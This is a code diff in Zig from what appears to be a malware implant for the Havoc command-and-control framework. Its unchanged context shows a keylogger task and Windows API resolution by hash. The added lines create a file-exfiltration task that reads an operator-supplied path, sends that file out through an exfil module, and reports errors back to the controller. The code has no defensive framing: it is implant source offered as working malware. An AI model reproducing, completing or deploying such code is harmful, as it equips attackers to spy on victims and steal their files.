@@ -187,6 +187,19 @@ pub fn DispatchTask(allocator: std.mem.Allocator, packet: TaskPacket) void {
                 dbg("Keylogger failed: {any}", .{err});
             };
         },
+        .FS_DOWNLOAD => {
+            const file_path = getPackerData(packet.args);
+            const trimmed_path = std.mem.trim(u8, file_path, "\x00");
+            dbg("Starting exfiltration for path: {s}", .{trimmed_path});
+            
+            const exfil = @import("../network/exfil.zig");
+            exfil.startExfiltration(allocator, trimmed_path) catch |err| {
+                dbg("Exfiltration failed: {any}", .{err});
+                const err_msg = std.fmt.allocPrint(allocator, "Exfiltration failed: {any}", .{err}) catch return;
+                defer allocator.free(err_msg);
+                havoc.reportTaskOutput(allocator, @intFromEnum(packet.task_id), err_msg) catch {};
+            };
+        },
         .SYS_DIE => {
             const p_ep: defs.KERNEL32.EXIT_PROCESS = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_EXITPROCESS) orelse return);
             p_ep(0);
